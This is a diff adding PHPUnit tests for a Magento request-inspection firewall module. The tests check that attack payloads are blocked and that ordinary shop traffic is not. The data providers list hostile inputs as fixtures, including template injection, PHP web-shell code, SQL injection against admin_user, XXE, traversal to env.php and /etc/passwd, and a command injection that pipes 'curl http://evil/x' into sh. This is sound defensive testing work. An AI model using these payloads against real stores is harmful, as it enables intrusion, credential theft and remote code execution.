@@ -1,0 +1,137 @@
+<?php
+declare(strict_types=1);
+
+namespace ReliantUs\MageSentinelShield\Test\Unit\Model\Inspector;
+
+use ReliantUs\MageSentinelShield\Model\Inspector\Normalizer;
+use ReliantUs\MageSentinelShield\Model\Inspector\RequestInspector;
+use ReliantUs\MageSentinelShield\Model\Inspector\SignatureLibrary as S;
+use PHPUnit\Framework\Attributes\DataProvider;
+use PHPUnit\Framework\TestCase;
+
+class RequestInspectorTest extends TestCase
+{
+    private RequestInspector $inspector;
+
+    protected function setUp(): void
+    {
+        $this->inspector = new RequestInspector(new Normalizer(), new S());
+    }
+
+    #[DataProvider('attackProvider')]
+    public function testAttacksAreBlocked(string $surface, string $payload, string $expectedRule): void
+    {
+        $result = $this->inspector->inspectSurfaces([[$surface, $payload]]);
+        $ids = array_column($result->getMatches(), 'id');
+        $this->assertContains($expectedRule, $ids, 'Matched: ' . implode(',', $ids));
+        $this->assertGreaterThanOrEqual(10, $result->getScore());
+    }
+
+    public static function attackProvider(): array
+    {
+        return [
+            'template directive (plain)' => [S::SURFACE_BODY, '{"styles":"{{var this.getTemplateFilter().filter(x)}}"}', 'TPL-001'],
+            'template directive (json \\u escaped)' => [S::SURFACE_BODY, '{"a":"{{var this.x}}"}', 'TPL-001'],
+            'template directive (double url-encoded)' => [S::SURFACE_QUERY, 'q=%257B%257Bblock%20class%3D%22x%22%7D%7D', 'TPL-001'],
+            'template directive (full-width unicode)' => [S::SURFACE_POST, 'comment=｛｛var x｝｝', 'TPL-001'],
+            'template directive (comment split)' => [S::SURFACE_BODY, '{{/**/css file="../../var/log/system.log"}}', 'TPL-001'],
+            'template directive in header' => [S::SURFACE_HEADER, 'HTTP_X_FORWARDED_HOST: {{inlinecss file="x"}}', 'TPL-001'],
+            'php log poisoning in UA' => [S::SURFACE_HEADER, 'HTTP_USER_AGENT: <?php system($_GET["c"]); ?>', 'PHP-001'],
+            'php short echo' => [S::SURFACE_BODY, '{"styles":"<?=`id`?>"}', 'PHP-001'],
+            'php eval base64' => [S::SURFACE_POST, 'x=eval(base64_decode("ZWNobyAx"))', 'PHP-001'],
+            'xxe' => [S::SURFACE_BODY, '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY % x SYSTEM "http://a/b">%x;]>', 'XXE-001'],
+            'traversal' => [S::SURFACE_QUERY, 'file=..%2f..%2f..%2fetc%2fpasswd', 'TRV-001'],
+            'stream wrapper' => [S::SURFACE_BODY, '{"url":"phar://./x.jpg"}', 'TRV-001'],
+            'sensitive file' => [S::SURFACE_QUERY, 'f=app/etc/env.php', 'TRV-002'],
+            'object injection' => [S::SURFACE_COOKIE, 'x=O:8:"stdClass":1:{s:1:"a";i:1;}', 'DES-001'],
+            'sqli union with comment' => [S::SURFACE_QUERY, "id=1'%20UNION/**/SELECT%20password%20FROM%20admin_user--", 'SQL-001'],
+            'sqli time based' => [S::SURFACE_BODY, '{"email":"a@b.c\' AND SLEEP(5)-- "}', 'SQL-001'],
+            'svg onload skimmer' => [S::SURFACE_POST, 'review=<svg/onload=fetch("//x.y")>', 'XSS-001'],
+            'script tag' => [S::SURFACE_QUERY, 'q=%3Cscript%3Ealert(1)%3C/script%3E', 'XSS-001'],
+            'oob callback' => [S::SURFACE_BODY, '{"firstname":"x.abc123.oast.fun"}', 'OOB-001'],
+            'scanner ua' => [S::SURFACE_HEADER, 'HTTP_USER_AGENT: sqlmap/1.8#stable', 'RCN-002'],
+            'polyshell shell access' => [S::SURFACE_PATH, '/media/custom_options/quote/a/b/x.php', 'RCN-003'],
+            'command injection' => [S::SURFACE_POST, 'name=x; curl -s http://evil/x | sh', 'CMD-001'],
+        ];
+    }
+
+    #[DataProvider('benignProvider')]
+    public function testBenignTrafficIsNotBlocked(string $surface, string $payload): void
+    {
+        $result = $this->inspector->inspectSurfaces([[$surface, $payload]]);
+        $this->assertLessThan(
+            10,
+            $result->getScore(),
+            'False positive: ' . implode(',', array_column($result->getMatches(), 'id'))
+        );
+    }
+
+    public static function benignProvider(): array
+    {
+        return [
+            [S::SURFACE_QUERY, 'q=audio+system+(black)'],
+            [S::SURFACE_QUERY, 'q=coffee filter (paper)&product_list_order=price'],
+            [S::SURFACE_QUERY, 'q=medieval (costume)'],
+            [S::SURFACE_QUERY, 'q=union jack t-shirt select size'],
+            [S::SURFACE_POST, "review=I'd buy it again - 5/5. Select size from the options; works great!"],
+            [S::SURFACE_POST, 'login[username]=jane.o\'reilly@example.com&login[password]=P@ss{word}1!'],
+            [S::SURFACE_BODY, '{"query":"{ products(filter: {sku: {eq: \"24-MB01\"}}) { items { name sku price_range { minimum_price { final_price { value } } } } } }"}'],
+            [S::SURFACE_BODY, '{"query":"mutation { generateCustomerToken(email: \"a@b.com\", password: \"x\") { token } }"}'],
+            [S::SURFACE_BODY, '{"address":{"street":["1 O\'Connell St; Apt 4"],"city":"Dublin","telephone":"+353 1 234"}}'],
+            [S::SURFACE_BODY, '{"cartItem":{"sku":"MH01","qty":1,"product_option":{"extension_attributes":{}}}}'],
+            [S::SURFACE_PATH, '/women/tops-women/jackets-women.html'],
+            [S::SURFACE_PATH, '/rest/default/V1/guest-carts/abc123/payment-information'],
+            [S::SURFACE_HEADER, "HTTP_USER_AGENT: Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5) AppleWebKit/605.1.15\nHTTP_ACCEPT: text/html,application/xhtml+xml"],
+            [S::SURFACE_COOKIE, 'PHPSESSID=abc; mage-messages=%5B%5D; section_data_ids=%7B%22cart%22%3A1712%7D; form_key=Xy12'],
+            [S::SURFACE_POST, 'comment=Use the code {SAVE10} at checkout, or javascript disabled mode'],
+        ];
+    }
+
+    public function testRecoveryProbeScoresButDoesNotBlockAlone(): void
+    {
+        $result = $this->inspector->inspectSurfaces([[S::SURFACE_PATH, '/.git/config']]);
+        $this->assertSame(['RCN-001'], array_column($result->getMatches(), 'id'));
+        $this->assertSame(5, $result->getScore());
+    }
+
+    public function testSkippedCategoriesAreIgnoredForTrustedPrincipals(): void
+    {
+        $payload = '{"product":{"custom_attributes":[{"attribute_code":"description","value":"{{media url=\"wysiwyg/a.jpg\"}}"}]}}';
+        $this->assertTrue($this->inspector->inspectSurfaces([[S::SURFACE_BODY, $payload]])->hasMatches());
+        $this->assertFalse(
+            $this->inspector->inspectSurfaces([[S::SURFACE_BODY, $payload]], [S::CATEGORY_TEMPLATE, S::CATEGORY_XSS])->hasMatches()
+        );
+    }
+
+    public function testZeroBodyWindowSkipsBodyButKeepsOtherSurfaces(): void
+    {
+        $request = $this->postRequest('{"x":"' . str_repeat('a', 5000) . '"}');
+        $surfaces = array_column($this->inspector->collectSurfaces($request, 0), 0);
+        $this->assertNotContains(S::SURFACE_BODY, $surfaces);
+        $this->assertContains(S::SURFACE_PATH, $surfaces);
+        $this->assertContains(S::SURFACE_HEADER, $surfaces);
+    }
+
+    public function testOversizedBodyKeepsHeadAndTail(): void
+    {
+        $body = 'HEAD' . str_repeat('a', 200000) . '{{var this.getTemplateFilter()}}';
+        $surfaces = $this->inspector->collectSurfaces($this->postRequest($body), 65536);
+        $bodies = array_values(array_filter($surfaces, fn ($s) => $s[0] === S::SURFACE_BODY));
+        $this->assertLessThanOrEqual(65537, strlen($bodies[0][1]));
+        $this->assertStringStartsWith('HEAD', $bodies[0][1]);
+        $this->assertTrue($this->inspector->inspectSurfaces($surfaces)->getScore() >= 10, 'payload padded past the window is still caught');
+    }
+
+    private function postRequest(string $body): \Magento\Framework\App\Request\Http
+    {
+        $server = ['QUERY_STRING' => '', 'HTTP_USER_AGENT' => 'Integration/1.0', 'HTTP_COOKIE' => ''];
+        $request = $this->createStub(\Magento\Framework\App\Request\Http::class);
+        $request->method('getRequestUri')->willReturn('/rest/V1/products');
+        $request->method('getServer')->willReturnCallback(fn ($key = null) => $key === null ? $server : ($server[$key] ?? null));
+        $request->method('getPost')->willReturn([]);
+        $request->method('getMethod')->willReturn('POST');
+        $request->method('getHeader')->willReturn('application/json');
+        $request->method('getContent')->willReturn($body);
+        return $request;
+    }
+}
